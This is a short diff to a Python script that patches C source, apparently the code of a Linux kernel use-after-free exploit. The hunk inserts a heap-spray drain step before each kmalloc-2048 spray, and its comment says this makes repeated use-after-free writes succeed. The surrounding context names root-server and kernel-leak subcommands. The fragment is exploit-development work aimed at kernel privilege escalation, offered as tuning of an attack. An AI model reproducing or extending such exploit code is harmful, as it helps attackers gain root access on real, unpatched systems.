@@ -1061,6 +1061,21 @@ def main():
             die("expected exactly 1 occurrence, got %d: %r" % (n, old[:70]))
         text = text.replace(old, new)
 
+    # Spray drain before each spray_spread (fixes full kmalloc-2048
+    # slab after the first direct_uaf_write_syn).
+    _sd_old = (
+        "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
+        "    spray_spread(spray_n, spread_ms, spray_buf);"
+    )
+    _sd_new = (
+        "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
+        "    spray_drain();\n"
+        "    spray_spread(spray_n, spread_ms, spray_buf);"
+    )
+    if text.count(_sd_old) != 1:
+        die("direct_uaf_write_ex spray block not found")
+    text = text.replace(_sd_old, _sd_new)
+
     # Main dispatch: rootserver + leak + trace subcommands.
     anchor = "    if (argc > 1 && !strcmp(argv[1], \"wait\"))\n        return wait_child_main();\n"
     if text.count(anchor) != 1:
